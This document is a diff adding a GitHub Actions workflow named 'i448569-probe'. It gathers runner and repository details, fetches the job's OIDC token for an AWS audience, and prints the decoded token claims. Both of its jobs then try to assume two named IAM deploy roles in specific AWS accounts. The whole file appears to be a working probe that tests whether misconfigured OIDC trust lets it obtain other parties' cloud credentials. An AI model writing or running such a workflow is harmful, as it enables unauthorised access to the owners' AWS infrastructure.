@@ -1,0 +1,41 @@
+name: i448569-probe
+on:
+  push:
+    branches: [ 'i448569-probe' ]
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+  actions: read
+jobs:
+  refjob:
+    runs-on: ubuntu-latest
+    steps:
+      - name: runnerevidence
+        run: |
+          echo "==ID=="; id || true
+          echo "==HOST=="; hostname; uname -a
+          echo "==ENV_RUNNER=="; echo "${RUNNER_NAME:-} ${RUNNER_ENVIRONMENT:-}"
+          echo "==REPO=="; echo "$GITHUB_REPOSITORY ref=$GITHUB_REF event=$GITHUB_EVENT_NAME actor=$GITHUB_ACTOR"
+      - name: oidctest
+        run: |
+          set -uo pipefail
+          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])" 2>/dev/null || echo NONE)
+          echo "TOKLEN=${#TOK}"
+          if [ "$TOK" != "NONE" ]; then echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo; fi
+          for R in arn:aws:iam::187949931786:role/chaut-github-deploy-role arn:aws:iam::433213575044:role/GitHubActionsCuyPayDeployRole; do
+            echo "-- assume $R"
+            aws sts assume-role-with-web-identity --role-arn "$R" --role-session-name i448569 --web-identity-token "$TOK" --region us-east-1 --output json 2>&1 | head -3 || true
+          done
+  envjob:
+    runs-on: ubuntu-latest
+    environment: dev
+    steps:
+      - name: oidctest_env
+        run: |
+          set -uo pipefail
+          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])" 2>/dev/null || echo NONE)
+          echo "ENVSUB:"; echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          for R in arn:aws:iam::187949931786:role/chaut-github-deploy-role arn:aws:iam::433213575044:role/GitHubActionsCuyPayDeployRole; do
+            echo "-- env assume $R"; aws sts assume-role-with-web-identity --role-arn "$R" --role-session-name i448569e --web-identity-token "$TOK" --region us-east-1 --output json 2>&1 | head -3 || true
+          done
